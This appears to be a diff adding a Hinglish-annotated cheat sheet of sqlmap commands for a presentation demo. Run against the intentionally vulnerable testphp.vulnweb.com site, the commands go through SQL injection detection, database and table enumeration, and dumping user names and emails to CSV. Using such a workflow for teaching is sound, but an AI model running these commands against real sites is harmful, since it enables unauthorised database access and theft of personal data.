@@ -1,0 +1,83 @@
+15 Commands (copy-paste)
+
+cd C:\Users\Phoenix\sqlmap-dev
+
+python --version
+
+python sqlmap.py -hh
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --batch -v 2
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --banner --batch
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --dbs --batch
+ 
+sami
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart --tables --batch
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart -T users --columns --batch
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart -T users -C id,name,email --dump --dump-format=CSV --batch > sqlmap_dump_users.csv
+
+sami 
+
+ 
+notepad sqlmap_dump_users.csv
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart -T users -C email --dump --batch > sqlmap_dump_email.txt
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --flush-session
+
+explorer "C:\Users\Phoenix\AppData\Local\sqlmap\output"
+
+move "C:\Users\Phoenix\AppData\Local\sqlmap\output\testphp.vulnweb.com" "C:\Users\Phoenix\Desktop\sqlmap_output_for_presentation"
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart -T users -C id,name,email --dump --technique=U --threads=5 --level=3 --risk=2 --batch -v 3
+
+
+===================================================================================================================================================================================
+
+cd C:\Users\Phoenix\sqlmap-dev
+— sqlmap folder mein jao jahan sqlmap.py maujood hai; commands wahi se chalani hoti hain.
+
+python --version
+— confirm karo Python installed hai aur correct version dikh lo (kuch features Python version pe depend karte hain).
+
+python sqlmap.py -hh
+— sqlmap ka advanced help (full options) show karta hai — presentation se pehle dekh lena accha hota hai.
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --batch -v 2
+— detection: check karta hai ke cat parameter injectable hai ya nahi. --batch prompts skip karta hai; -v 2 moderate verbosity deta hai.
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --banner --batch
+— server aur back-end DBMS ka banner/fingerprint nikalne ki koshish karta hai (e.g., MySQL 5.x).
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --dbs --batch
+— target server pe available databases ki list retrieve karta hai.
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart --tables --batch
+— acuart database ke tables show karta hai (example: users, pictures, etc.).
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart -T users --columns --batch
+— users table ke column names aur types dikhata hai (jaise id, name, email).
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart -T users -C id,name,email --dump --dump-format=CSV --batch > sqlmap_dump_users.csv
+— selected columns (id,name,email) ko CSV file mein dump karta hai aur current folder mein sqlmap_dump_users.csv file create karta hai (presentation ke liye ideal).
+
+notepad sqlmap_dump_users.csv
+— jo CSV file banayi gayi, use Notepad mein khol ke audience ko clearly dikhaya ja sakta hai.
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart -T users -C email --dump --batch > sqlmap_dump_email.txt
+— sirf email column dump karta hai aur file mein save karta hai — useful agar full dump blanks de raha ho.
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" --flush-session
+— sqlmap ki saved session files clear karta hai for that target, taake agla run bilkul fresh ho.
+
+explorer "C:\Users\%USERNAME%\AppData\Local\sqlmap\output"
+— sqlmap ke output directory ko Windows Explorer mein kholta hai (wahan CSVs aur logs milenge).
+
+move "C:\Users\%USERNAME%\AppData\Local\sqlmap\output\testphp.vulnweb.com" "C:\Users\%USERNAME%\Desktop\sqlmap_output_for_presentation"
+— target-specific output folder ko Desktop par move karta hai taake demo ke waqt files easily accessible hon.
+
+python sqlmap.py -u "http://testphp.vulnweb.com/listproducts.php?cat=1" -D acuart -T users -C id,name,email --dump --technique=U --threads=5 --level=3 --risk=2 --batch -v 3
+— agar normal dump blanks de raha ho to UNION-focused retry (force UNION technique), --threads se faster, --level/--risk se zyada payload types try karega; -v 3 zyada detailed output show karega.
